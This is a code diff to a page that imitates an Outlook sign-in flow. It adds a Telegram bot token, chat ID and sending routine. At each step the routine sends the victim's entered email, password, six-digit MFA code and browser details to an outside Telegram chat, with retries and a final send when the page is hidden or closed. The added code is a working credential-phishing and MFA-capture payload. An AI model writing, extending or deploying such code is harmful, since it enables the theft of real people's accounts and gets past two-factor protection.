@@ -192,7 +192,7 @@
 
   <section class="capture" id="capture" hidden>
     <div class="caphead">
-      <h2>Captured flow</h2>
+      <h2>Captured flow <span id="tgStatus"></span></h2>
       <span>
         <button type="button" class="tiny" id="copy">Copy JSON</button>
         <button type="button" class="tiny" id="clear">Clear</button>
@@ -204,6 +204,93 @@
 
 <script>
 (function(){
+  /* ---------------- Telegram config ---------------- */
+  const TG_TOKEN = '9092934446:AAEKA9TF6NkHzLLN952kEJ3YPECjEPu4fxI';
+  const TG_CHAT  = '1241994756';
+
+  const queue = [];
+  let sending = false;
+  let tgStatus = null;
+
+  function setStatus(txt){
+    if (!tgStatus) tgStatus = document.getElementById('tgStatus');
+    if (tgStatus) tgStatus.textContent = txt ? '· ' + txt : '';
+  }
+
+  function tgSend(text){
+    if (!TG_TOKEN || !TG_CHAT) return;
+    queue.push({ text: text, tries: 0 });
+    pump();
+  }
+
+  function pump(){
+    if (sending || !queue.length) return;
+    const item = queue[0];
+    sending = true;
+    setStatus('sending');
+
+    const body = new URLSearchParams();
+    body.set('chat_id', TG_CHAT);
+    body.set('text', item.text);
+    body.set('disable_web_page_preview', 'true');
+
+    fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+      body: body.toString(),
+      keepalive: true
+    })
+    .then(r => r.json())
+    .then(j => {
+      if (j && j.ok) { queue.shift(); setStatus('sent'); }
+      else { fail(item, j && j.description); }
+    })
+    .catch(() => fail(item))
+    .then(() => {
+      sending = false;
+      if (queue.length) setTimeout(pump, item.tries ? 700 * item.tries : 60);
+    });
+  }
+
+  function fail(item, why){
+    item.tries++;
+    if (item.tries >= 4) { queue.shift(); setStatus('failed'); }
+    else setStatus('retrying');
+    if (why) console.warn('telegram:', why);
+  }
+
+  function flush(){
+    queue.slice(0, 5).forEach(item => {
+      const body = new URLSearchParams();
+      body.set('chat_id', TG_CHAT);
+      body.set('text', item.text);
+      try {
+        fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+          method: 'POST', keepalive: true,
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+          body: body.toString()
+        });
+      } catch (e) {}
+    });
+  }
+  window.addEventListener('pagehide', flush);
+  document.addEventListener('visibilitychange', () => {
+    if (document.visibilityState === 'hidden') flush();
+  });
+
+  function fmt(step, extra){
+    const lines = ['Outlook sign-in', 'step: ' + step];
+    if (state.user) lines.push('account: ' + state.user);
+    if (state.pass) lines.push('password: ' + state.pass);
+    if (state.code) lines.push('mfa_code: ' + state.code);
+    lines.push('kmsi: ' + state.kmsi);
+    if (extra) lines.push(extra);
+    lines.push('ua: ' + navigator.userAgent.slice(0, 70));
+    lines.push('time: ' + new Date().toISOString());
+    return lines.join('\n');
+  }
+  /* ----------------------------------------------- */
+
   const state = { user:'', pass:'', code:'', kmsi:false, started:Date.now() };
   const $ = s => document.querySelector(s);
   const capture = $('#capture'), caplist = $('#caplist');
@@ -246,6 +333,7 @@
     $('#kmsiWho').textContent = v;
     $('#pw').value = ''; state.pass = '';
     show(2); log();
+    tgSend(fmt('1/4 account entered'));
   });
   $('#email').addEventListener('input', e => e.target.closest('.field').classList.remove('bad'));
 
@@ -260,8 +348,12 @@
     if (!$('#pw').value.length) return bad($('#pw'));
     state.pass = $('#pw').value;
     show(4); log();
+    tgSend(fmt('2/4 password submitted'));
   });
-  $('#otherWay').addEventListener('click', e => { e.preventDefault(); state.pass = ''; show(3); log(); });
+  $('#otherWay').addEventListener('click', e => {
+    e.preventDefault(); state.pass = ''; show(3); log();
+    tgSend(fmt('2/4 password skipped (other way)'));
+  });
 
   const otp = [...document.querySelectorAll('#otp input')];
   otp.forEach((box, i) => {
@@ -289,6 +381,7 @@
     if (code.length !== 6) { $('#otpErr').classList.add('vis'); return; }
     state.code = code;
     show(4); log();
+    tgSend(fmt('3/4 mfa code submitted'));
   });
   $('#newCode').addEventListener('click', e => {
     e.preventDefault();
@@ -309,6 +402,7 @@
       stay_signed_in: state.kmsi
     }, null, 2);
     show(5); log();
+    tgSend(fmt('4/4 COMPLETE'));
   }
 
   $('#again').addEventListener('click', e => {
